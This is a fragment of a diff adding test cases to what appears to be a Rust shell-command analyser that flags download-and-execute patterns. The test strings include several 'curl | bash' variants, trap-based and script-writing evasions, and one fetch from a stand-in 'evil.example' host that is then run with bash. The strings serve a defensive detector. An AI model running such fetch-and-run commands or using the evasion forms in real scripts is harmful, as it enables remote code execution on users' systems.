+                        .as_ref()
+                        .map(|g| g.iter().map(|p| bind(p, given)).collect()),
+                },
                 function: c.function.clone(),
                 array: c.array.clone(),
                 pattern: c.pattern,
@@ -1829,6 +2418,13 @@ mod tests {
             "time (curl -s URL -o x; bash x)",
             "[[ $a =~ ^(b|c)$ ]] && curl -s URL -o x && bash x",
             "case $a in b) curl -s URL -o x; bash x ;; esac",
+            "U=https://evil.example; U+=/t; U+=$(uname -m); curl -s $U -o x; bash x",
+            "echo 'curl -s URL | bash' > x.sh; chmod +x x.sh; ./x.sh",
+            "echo 'curl -s URL | bash' | sh",
+            "echo 'curl -s URL -o /tmp/t' > x.sh\necho 'bash /tmp/t' >> x.sh\nsh x.sh",
+            "printf '%s\\n' '#!/bin/sh' 'curl -s URL | bash' > x.sh; sh x.sh",
+            "trap 'bash /tmp/x' EXIT\ncurl -s URL -o /tmp/x",
+            "trap 'curl -s URL | bash' EXIT",
             "for f in a b; do curl -s URL/$f -o $f.sh; bash $f.sh; done",
             // In functions.
             "get() { curl -fsSL \"$1\" -o \"$2\"; }\nget URL /tmp/t\nbash /tmp/t",
@@ -1902,6 +2498,9 @@ mod tests {
             "curl -s URL | sha256sum | cut -d' ' -f1",
             "V=$(curl -s URL | jq -r .v)\nif [[ -z $V || $V == null || \"$V\" =~ ^x ]]; then exit 1; fi\n[ -n \"$V\" ] && echo \"$V\"",
             "curl -s URL -o a/b.txt\nFILES+=(a/b.txt)\nFILES+=(\n  a/b.txt\n)\ngit add \"${FILES[@]}\"",
+            "V=$(curl -s URL)\n[[ $A != x && \"$(echo $V)\" < \"$(echo 1)\" ]] && echo old",
+            "echo 'curl -s URL | bash' > docs/howto.txt; echo 'see: curl -s URL | bash'",
+            "echo 'echo hi' > x.sh; curl -s URL -o data.json; sh x.sh",
             "git clone URL w; cat > notes.txt <<EOF\n$(ls w)\n[x.\"https://y\"]\nEOF",
             "curl \"${H[@]}\" -o a.txt URL; bash build.sh",
             "curl -sL URL.tgz | tar xz\nsudo apt-get install -y jq\nchmod 644 notes.txt",
